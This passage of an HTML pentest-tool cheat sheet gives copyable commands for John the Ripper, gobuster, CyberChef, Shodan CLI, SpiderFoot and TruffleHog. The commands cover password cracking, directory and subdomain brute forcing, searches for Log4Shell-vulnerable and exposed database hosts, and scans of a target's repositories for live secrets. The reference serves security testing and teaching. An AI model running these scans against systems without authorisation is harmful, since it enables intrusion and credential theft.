+<span class="cmd-line">john hash.txt --wordlist=rockyou.txt --rules</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">--wordlist</td><td class="flag-desc"><b>Wordlist</b> &mdash; Dictionary file</td></tr><tr><td class="flag-name">--format</td><td class="flag-desc"><b>Hash type</b> &mdash; Force specific hash format: NT, md5crypt, bcrypt</td></tr><tr><td class="flag-name">--show</td><td class="flag-desc"><b>Show</b> &mdash; Display cracked hashes</td></tr><tr><td class="flag-name">--incremental</td><td class="flag-desc"><b>Brute force</b> &mdash; Try all char combinations</td></tr><tr><td class="flag-name">--rules</td><td class="flag-desc"><b>Rules</b> &mdash; Apply word transformation rules</td></tr><tr><td class="flag-name">--restore</td><td class="flag-desc"><b>Restore session</b> &mdash; Continue interrupted session</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://www.openwall.com/john/" target="_blank" rel="noopener noreferrer">https://www.openwall.com/john/</a></li><li><a href="https://github.com/openwall/john" target="_blank" rel="noopener noreferrer">https://github.com/openwall/john</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Utilities">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #7a9ab0">
+    <span class="cat-icon">&#128295;</span>
+    <span class="cat-title" style="color:#7a9ab0">Utilities</span>
+    <span class="cat-count">5 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Utilities" id="t26">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">26</div>
+    <div class="tool-info">
+      <div class="tool-name">gobuster <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Directory/DNS/VHost Bruteforcer)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fast Go-based brute-forcer for web directories, DNS subdomains, and virtual hosts. Alternative to dirb/DirBuster.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install github.com/OJ/gobuster/v3@latest</span><span class="install-pill">sudo apt install gobuster</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Directory scan &mdash; Brute directories</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w /usr/share/wordlists/dirb/common.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With extensions &mdash; Add file extensions</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w common.txt -x php,txt,html,bak</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Skip SSL verify &mdash; -k = ignore SSL cert errors</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w common.txt -k</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// DNS subdomains &mdash; Enumerate DNS subdomains</span>
+<span class="cmd-line">gobuster dns -d target.com -w subdomains.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// VHost enum &mdash; Find virtual hosts</span>
+<span class="cmd-line">gobuster vhost -u https://target.com -w vhosts.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Filter status &mdash; Only show these codes</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w common.txt -s 200,302</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Threads &mdash; 50 concurrent threads</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w common.txt -t 50</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With auth cookie &mdash; Authenticated scan</span>
+<span class="cmd-line">gobuster dir -u https://target.com -w common.txt -c 'session=abc'</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">dir / dns / vhost</td><td class="flag-desc"><b>Mode</b> &mdash; Operating mode</td></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>URL</b> &mdash; Target URL</td></tr><tr><td class="flag-name">-w</td><td class="flag-desc"><b>Wordlist</b> &mdash; Path to wordlist</td></tr><tr><td class="flag-name">-x</td><td class="flag-desc"><b>Extensions</b> &mdash; File extensions to append</td></tr><tr><td class="flag-name">-t</td><td class="flag-desc"><b>Threads</b> &mdash; Concurrent threads (default 10)</td></tr><tr><td class="flag-name">-s</td><td class="flag-desc"><b>Status filter</b> &mdash; Only show matching status codes</td></tr><tr><td class="flag-name">-k</td><td class="flag-desc"><b>Skip SSL</b> &mdash; Ignore invalid certificates</td></tr><tr><td class="flag-name">-c</td><td class="flag-desc"><b>Cookie</b> &mdash; Set session cookie</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/OJ/gobuster" target="_blank" rel="noopener noreferrer">https://github.com/OJ/gobuster</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Utilities" id="t27">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">27</div>
+    <div class="tool-info">
+      <div class="tool-name">CyberChef <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Cyber Swiss Army Knife)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge ">Utilities</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Browser-based encoding, decoding, hashing, and analysis tool. 300+ operations. Essential for CTF, JWT decode, base64, XOR, AES decryption, and format conversion.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">https://gchq.github.io/CyberChef/  (web — no install)</span><span class="install-pill">docker run -p 8000:8000 mpepping/cyberchef</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Base64 decode &mdash; Decode base64</span>
+<span class="cmd-line">Input: b64 string &gt; Operations: From Base64 &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// JWT decode &mdash; Decode JWT without key</span>
+<span class="cmd-line">Input: JWT token &gt; Operations: JWT Decode &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Hash identify &mdash; Identify hash type</span>
+<span class="cmd-line">Input: hash string &gt; Operations: Analyse Hash &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// URL decode &mdash; Percent-decode URL</span>
+<span class="cmd-line">Input: %41%42%43 &gt; Operations: URL Decode &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Hex to text &mdash; Hex decode</span>
+<span class="cmd-line">Input: hex &gt; Operations: From Hex &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Magic auto-detect &mdash; Auto-decode any encoding</span>
+<span class="cmd-line">Input: encoded data &gt; Operations: Magic &gt; BAKE</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// AES decrypt &mdash; Decrypt AES ciphertext</span>
+<span class="cmd-line">Operations: AES Decrypt &gt; enter key+IV &gt; BAKE</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">BAKE</td><td class="flag-desc"><b>Run recipe</b> &mdash; Execute the current operation chain</td></tr><tr><td class="flag-name">Magic</td><td class="flag-desc"><b>Auto-detect</b> &mdash; Try all possible decodings automatically</td></tr><tr><td class="flag-name">Recipe</td><td class="flag-desc"><b>Chain</b> &mdash; Combine multiple operations sequentially</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://gchq.github.io/CyberChef/" target="_blank" rel="noopener noreferrer">https://gchq.github.io/CyberChef/</a></li><li><a href="https://github.com/gchq/CyberChef" target="_blank" rel="noopener noreferrer">https://github.com/gchq/CyberChef</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Utilities" id="t28">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">28</div>
+    <div class="tool-info">
+      <div class="tool-name">Shodan CLI <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Internet Device Search Engine)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Search engine for internet-connected devices. Find exposed services, default credentials, open databases, and vulnerable versions passively.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">pip3 install shodan &amp;&amp; shodan init YOUR_API_KEY</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Org search &mdash; All IPs for an organization</span>
+<span class="cmd-line">shodan search 'org:"Company Name"'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Host info &mdash; Full details for an IP</span>
+<span class="cmd-line">shodan host 8.8.8.8</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// CVE search &mdash; Find Log4Shell-vulnerable hosts</span>
+<span class="cmd-line">shodan search 'vuln:CVE-2021-44228'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Exposed Mongo &mdash; Unauthenticated MongoDB</span>
+<span class="cmd-line">shodan search 'product:MongoDB' --fields ip_str,port,org</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Exposed Elastic &mdash; Exposed Elasticsearch</span>
+<span class="cmd-line">shodan search 'product:Elasticsearch port:9200'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Download results &mdash; Save search results</span>
+<span class="cmd-line">shodan download results.json.gz 'org:Company'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Count results &mdash; Count matching hosts</span>
+<span class="cmd-line">shodan count 'port:22 openssh'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// My IP &mdash; Get your external IP address</span>
+<span class="cmd-line">shodan myip</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">search</td><td class="flag-desc"><b>Search</b> &mdash; Query Shodan with filters</td></tr><tr><td class="flag-name">host</td><td class="flag-desc"><b>Host lookup</b> &mdash; Full info for specific IP</td></tr><tr><td class="flag-name">count</td><td class="flag-desc"><b>Count</b> &mdash; Count results without downloading</td></tr><tr><td class="flag-name">download</td><td class="flag-desc"><b>Download</b> &mdash; Save gzipped JSON results</td></tr><tr><td class="flag-name">--fields</td><td class="flag-desc"><b>Filter fields</b> &mdash; Output only specified data fields</td></tr><tr><td class="flag-name">init</td><td class="flag-desc"><b>Setup</b> &mdash; Set your API key</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://cli.shodan.io" target="_blank" rel="noopener noreferrer">https://cli.shodan.io</a></li><li><a href="https://help.shodan.io" target="_blank" rel="noopener noreferrer">https://help.shodan.io</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Utilities" id="t29">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">29</div>
+    <div class="tool-info">
+      <div class="tool-name">SpiderFoot <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Automated OSINT Platform)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Automated OSINT with 200+ modules and web UI. Aggregates intelligence from DNS, WHOIS, social media, breach databases, and dark web sources automatically.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">pip3 install spiderfoot</span><span class="install-pill">git clone https://github.com/smicallef/spiderfoot &amp;&amp; pip3 install -r requirements.txt</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Web UI &mdash; Launch web interface</span>
+<span class="cmd-line">python3 sf.py -l 127.0.0.1:5001</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// CLI scan &mdash; CLI mode</span>
+<span class="cmd-line">python3 sfcli.py -s target.com -t INTERNET_NAME</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// All modules &mdash; Run all 200+ modules</span>
+<span class="cmd-line">python3 sfcli.py -s target.com -m all</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Single module &mdash; Specific module</span>
+<span class="cmd-line">python3 sfcli.py -s email@target.com -t EMAILADDR -m sfp_haveibeenpwned</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTML report &mdash; Generate report</span>
+<span class="cmd-line">python3 sfcli.py -s target.com -o report.html</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-s</td><td class="flag-desc"><b>Seed target</b> &mdash; Target to investigate</td></tr><tr><td class="flag-name">-t</td><td class="flag-desc"><b>Target type</b> &mdash; INTERNET_NAME / EMAILADDR / IP_ADDRESS / PHONE_NUMBER</td></tr><tr><td class="flag-name">-m</td><td class="flag-desc"><b>Modules</b> &mdash; Module names or 'all'</td></tr><tr><td class="flag-name">-o</td><td class="flag-desc"><b>Output</b> &mdash; Output report file</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/smicallef/spiderfoot" target="_blank" rel="noopener noreferrer">https://github.com/smicallef/spiderfoot</a></li><li><a href="https://www.spiderfoot.net" target="_blank" rel="noopener noreferrer">https://www.spiderfoot.net</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Utilities" id="t30">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">30</div>
+    <div class="tool-info">
+      <div class="tool-name">TruffleHog <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Secret Scanner in Code)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Scans Git repositories, commits, and filesystems for leaked secrets: API keys, passwords, tokens, AWS keys. Integrates with CI/CD.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">pip3 install trufflehog</span><span class="install-pill">go install github.com/trufflesecurity/trufflehog/v3@latest</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan GitHub repo &mdash; Full commit history scan</span>
+<span class="cmd-line">trufflehog git https://github.com/target/repo</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan local repo &mdash; Scan cloned local repo</span>
+<span class="cmd-line">trufflehog git file://./local_repo</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan filesystem &mdash; Scan directory for secrets</span>
+<span class="cmd-line">trufflehog filesystem /path/to/scan</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Org-wide scan &mdash; Scan all repos in org</span>
+<span class="cmd-line">trufflehog github --org=target-org</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Only verified &mdash; Only show confirmed secrets</span>
+<span class="cmd-line">trufflehog git https://github.com/target/repo --only-verified</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// JSON output &mdash; Machine-readable output</span>
+<span class="cmd-line">trufflehog git https://github.com/target/repo --json</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">git</td><td class="flag-desc"><b>Mode</b> &mdash; Git repository scan</td></tr><tr><td class="flag-name">filesystem</td><td class="flag-desc"><b>Mode</b> &mdash; Local file system scan</td></tr><tr><td class="flag-name">github</td><td class="flag-desc"><b>Mode</b> &mdash; GitHub org/user scan</td></tr><tr><td class="flag-name">--only-verified</td><td class="flag-desc"><b>Filter</b> &mdash; Show only confirmed active secrets</td></tr><tr><td class="flag-name">--json</td><td class="flag-desc"><b>JSON</b> &mdash; Output in JSON format</td></tr><tr><td class="flag-name">--org</td><td class="flag-desc"><b>Org</b> &mdash; Target GitHub organization</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/trufflesecurity/trufflehog" target="_blank" rel="noopener noreferrer">https://github.com/trufflesecurity/trufflehog</a></li></ul>
+  </div>
+</div>
+</div>
+</div>
+<button id="scrolltop" onclick="window.scrollTo({top:0,behavior:'smooth'})">&#8593;</button>
+<footer>
+  <div class="foot-brand">&#128737; BINARYSHIELD</div>
+  <div class="foot-links">
+    <a href="https://binaryshield.in" target="_blank" rel="noopener">Home</a>
+    <a href="https://github.com/binaryshield-in/hacking-tools-scripts" target="_blank" rel="noopener">GitHub</a>
+    <a href="https://binaryshield.in/blog.html" target="_blank" rel="noopener">Blog</a>
+    <a href="mailto:binaryshield.in@gmail.com">Contact</a>
+  </div>
+  <div class="foot-contrib">Want to contribute? &nbsp;<a href="mailto:binaryshield.in@gmail.com">binaryshield.in@gmail.com</a></div>
+</footer>
+<script>
+function toggleTool(header){
+  const body=header.nextElementSibling;
+  body.classList.toggle('collapsed');
+  header.classList.toggle('collapsed-hdr',body.classList.contains('collapsed'));
+}
+function expandAll(){
+  document.querySelectorAll('.tool-body').forEach(b=>b.classList.remove('collapsed'));
+  document.querySelectorAll('.tool-header').forEach(h=>h.classList.remove('collapsed-hdr'));
+}
+function collapseAll(){
+  document.querySelectorAll('.tool-body').forEach(b=>b.classList.add('collapsed'));
+  document.querySelectorAll('.tool-header').forEach(h=>h.classList.add('collapsed-hdr'));
+}
+function copyCmd(btn){
+  const line=btn.parentElement.querySelector('.cmd-line');
+  if(!line)return;
+  navigator.clipboard.writeText(line.innerText).then(()=>{
+    btn.textContent='COPIED!';btn.style.color='var(--green)';btn.style.borderColor='var(--green)';
+    setTimeout(()=>{btn.textContent='COPY';btn.style.color='';btn.style.borderColor='';},1800);
+  });
+}
+function filterCat(btn){
+  document.querySelectorAll('.fbtn').forEach(b=>b.classList.remove('active'));
+  btn.classList.add('active');
+  const cat=btn.getAttribute('data-cat');
+  document.querySelectorAll('.cat-section').forEach(s=>{
+    s.style.display=(cat==='All'||s.getAttribute('data-cat')===cat)?'':'none';
+  });
+  document.getElementById('no-results').style.display='none';
+}
+function globalSearch(q){
+  const query=q.toLowerCase().trim();
+  let found=0;
+  document.querySelectorAll('.cat-section').forEach(sec=>{
+    let sf=0;
+    sec.querySelectorAll('.tool-card').forEach(card=>{
+      const show=!query||card.innerText.toLowerCase().includes(query);
+      card.style.display=show?'':'none';
+      if(show)sf++;
+    });
+    sec.style.display=sf>0?'':'none';
+    found+=sf;
+  });
+  document.getElementById('no-results').style.display=(found===0&&query)?'block':'none';
+  if(query)document.querySelectorAll('.fbtn').forEach(b=>b.classList.remove('active'));
+}
+document.addEventListener('keydown',e=>{
+  const s=document.getElementById('glob-search');
+  if(e.key==='/'&&document.activeElement!==s){e.preventDefault();s.focus();}
+  if(e.key==='Escape'){s.value='';globalSearch('');}
+});
+window.addEventListener('scroll',()=>{
+  document.getElementById('scrolltop').classList.toggle('show',window.scrollY>300);
+});
+try{document.getElementById("fc-All").textContent="30";document.getElementById("fc-Recon").textContent="5";document.getElementById("fc-WebTesting").textContent="6";document.getElementById("fc-Network").textContent="3";document.getElementById("fc-OSINT").textContent="3";document.getElementById("fc-Exploitation").textContent="3";document.getElementById("fc-PostExploitation").textContent="2";document.getElementById("fc-Password").textContent="3";document.getElementById("fc-Utilities").textContent="5";}catch(e){}
+</script>
+</body>
+</html>
